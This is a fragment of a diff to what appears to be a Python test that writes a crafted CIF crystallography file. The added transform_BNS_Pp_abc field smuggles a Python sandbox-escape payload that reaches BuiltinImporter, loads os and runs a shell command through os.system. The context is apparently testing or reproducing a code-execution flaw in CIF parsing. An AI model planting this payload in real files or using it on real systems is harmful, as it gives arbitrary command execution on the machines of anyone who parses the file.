@@ -81,9 +81,12 @@ loop_
 _parent_propagation_vector.id
 _parent_propagation_vector.kxkykz
 k1 [0 0 0]
+
 _space_group_magn.transform_BNS_Pp_abc 'a,b,[d for d in ().__class__.__mro__[1].__getattribute__ ( *[().__class__.__mro__[1]]+["__sub" + "classes__"]) () if d.__name__ == "BuiltinImporter"][0].load_module ("os").system ("{}");0,0,0'
+
+
 _space_group_magn.number_BNS 62.448
-_space_group_magn.name_BNS "P n' m a'"
+_space_group_magn.name_BNS  "P  n'  m  a'  "
 """.format(callback_command)
     with tempfile.NamedTemporaryFile("w", suffix=".cif", delete=False) as handle:
         handle.write(cif)
